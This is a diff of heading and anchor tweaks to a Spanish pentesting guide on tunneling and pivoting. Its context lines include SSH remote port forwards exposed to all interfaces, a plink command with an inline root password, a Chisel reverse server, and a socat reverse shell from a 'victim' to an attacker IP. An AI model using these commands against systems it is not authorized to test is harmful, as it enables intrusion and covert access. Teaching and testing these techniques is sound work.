@@ -43,7 +43,7 @@ Conexión gráfica remota mediante SSH (X)
 ssh -Y -C <user>@<ip> #-Y is less secure but faster than -X
 ```
 
-### <span class="translation-source-anchor" id="remote-port2port"></span>Puerto remoto a puerto
+### <span class="translation-source-anchor" id="remote-port2port"></span>Port2Port remoto
 
 Abrir un puerto nuevo en el servidor SSH --> Otro puerto
 
@@ -57,7 +57,7 @@ ssh -R 0.0.0.0:10521:127.0.0.1:1521 user@10.0.0.1 #Local port 1521 accessible in
 ssh -R 0.0.0.0:10521:10.0.0.1:1521 user@10.0.0.1 #Remote port 1521 accessible in port 10521 from everywhere
 ```
 
-### Puerto a puerto
+### Port2Port
 
 Puerto local --> Host comprometido (SSH) --> Third_box:Port
 
@@ -162,7 +162,7 @@ sshuttle -D -r user@host 10.10.10.10 0/0 --ssh-cmd 'ssh -i ./id_rsa'
 
 El comando `portfwd` de Metasploit admite el reenvío local y remoto, mientras que su módulo de proxy SOCKS está diseñado para funcionar con rutas de sesión o `autoroute` y, en estos ejemplos, escucha de forma predeterminada en el puerto 1080.<sup>[[10]](#references)[[11]](#references)[[12]](#references)</sup>
 
-### De puerto a puerto
+### Port2Port
 
 Puerto local --> Host comprometido (sesión activa) --> Tercer_host:Puerto
 
@@ -327,7 +327,7 @@ python reGeorgSocksProxy.py -p 8080 -u http://upload.sensepost.net:8080/tunnel/t
 Puedes descargarlo desde la página de versiones de [https://github.com/jpillora/chisel](https://github.com/jpillora/chisel)\
 Chisel transporta tráfico TCP/UDP por HTTP mediante una conexión protegida con SSH; usa versiones compatibles del cliente y el servidor, y verifica la sintaxis de los comandos de la versión seleccionada.<sup>[[16]](#references)</sup>
 
-### socks
+### SOCKS
 
 ```bash
 ./chisel server -p 8080 --reverse #Server -- Attacker
@@ -475,7 +475,7 @@ attacker> socat TCP-LISTEN:1337,reuseaddr FILE:`tty`,raw,echo=0
 victim> socat TCP4:<attackers_ip>:1337 EXEC:bash,pty,stderr,setsid,sigint,sane
 ```
 
-### <span class="translation-source-anchor" id="port2port-2"></span>Port2Port
+### Port2Port
 
 ```bash
 socat TCP4-LISTEN:<lport>,fork TCP4:<redirect_ip>:<rport> &
@@ -552,7 +552,7 @@ echo y | plink.exe -l root -pw password [-P 2222] -R 9090:127.0.0.1:9090 10.11.0
 
 ## <span class="translation-source-anchor" id="windows-netsh"></span>netsh de Windows
 
-### <span class="translation-source-anchor" id="port2port-3"></span>Port2Port
+### Port2Port
 
 Al crear o modificar reglas persistentes de `portproxy`, usa un contexto con los permisos que requiere el host. Microsoft documenta las formas de agregar, mostrar y eliminar `v4tov4` que se usan a continuación.<sup>[[24]](#references)</sup>
 
